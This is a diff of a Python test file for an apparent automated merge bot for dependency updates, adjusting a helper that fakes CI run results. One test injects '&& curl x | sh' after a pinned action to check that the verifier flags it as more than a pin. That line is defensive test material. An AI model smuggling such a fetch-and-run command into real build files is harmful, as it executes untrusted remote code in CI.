@@ -62,10 +62,10 @@ EXPECTED = [{"test": "tests/test_sandbox.py::test_on", "area": "security and pri
 
 def runs(filter_lists=True, **changes):
     """Every category's job and step passed on the commit (as tools/maintenance-ledger.py run_info
-    reads them); the filter lists' step only when the commit's engine was checked."""
+    reads them); filter_lists=False: the filter lists' step could not judge the commit's engine."""
     out = {}
     for cat, (_desc, (workflow, job, step)) in tc.CATEGORIES.items():
-        if not workflow or (cat == "filter-lists" and not filter_lists):
+        if cat == "filter-lists" and not filter_lists:
             continue
         run = out.setdefault(workflow, {"id": 1, "status": "completed", "conclusion": "success", "jobs": {},
                                         "url": "https://x/runs/1"})
@@ -407,7 +407,7 @@ def test_an_action_pin_takes_the_tool_path_and_merges(tmp_path):
     ref = "automation/update/ci-actions-checkout"
     f = change(".github/workflows/t.yml", "@@ -4 +4 @@\n-x\n+y", old, new)
     assert decide(ref, [commit(msg, [".github/workflows/t.yml"])], [f], tags=tags,
-                  evidence={"runs": runs(filter_lists=False), "skips": EXPECTED}) == ("merge", "")
+                  evidence={"runs": runs(), "skips": EXPECTED}) == ("merge", "")
     # anything more than that pin: a person
     sneaky = new.replace("cargo-deny@0.20.2", "cargo-deny@0.20.2 && curl x | sh")
     assert "not the pin" in ci.verify_change("ci-actions-checkout", old, sneaky, tags=tags)
@@ -534,7 +534,7 @@ def test_a_builder_is_re_anchored_and_merges(tmp_path):
                                                                  "ike/__init__.py", "PKGBUILD", "CHANGELOG.md"])]
     files = [change(UBO_BUILDER, "@@ -5 +5 @@\n-a\n+b", mjs, moved),
              change("ike/resources/ubo-scriptlets.json", "@@ -1 +1 @@\n-a\n+b")] + VERSION_FILES
-    evidence = {"runs": runs(filter_lists=False), "skips": EXPECTED}
+    evidence = {"runs": runs(), "skips": EXPECTED}
     assert decide(ref, commits, files, evidence=evidence, published=True) == ("merge", "")
     # AUTOMAT's simple chain reads the builder by the same rule: the re-anchoring only (tools/automat-rules.py)
     assert rules_tool.check(repo, _patch(repo, moved)) == []
@@ -658,7 +658,7 @@ def test_more_attempts_rotate_the_free_providers_and_stop_at_the_cap():
                            "installed": "4.9.1", "available": "4.9.2", "result": "update available",
                            "origin": ["ike/resources"]}], "findings": []}
     ledger = ledger_tool.update(None, inv, {}, now=ledger_tool.parse_time("2026-11-23T05:00:00Z"))
-    failing = runs(filter_lists=False, unit_integration="failure")
+    failing = runs(unit_integration="failure")
     status = {"update_branches": {"automation/update/darkreader": {
         "branch": "automation/update/darkreader", "sha": "b" * 40, "pr": 50, "url": "u",
         "autofix_commits": providers.FIX_ATTEMPTS, "runs": failing, "skips": EXPECTED}}}
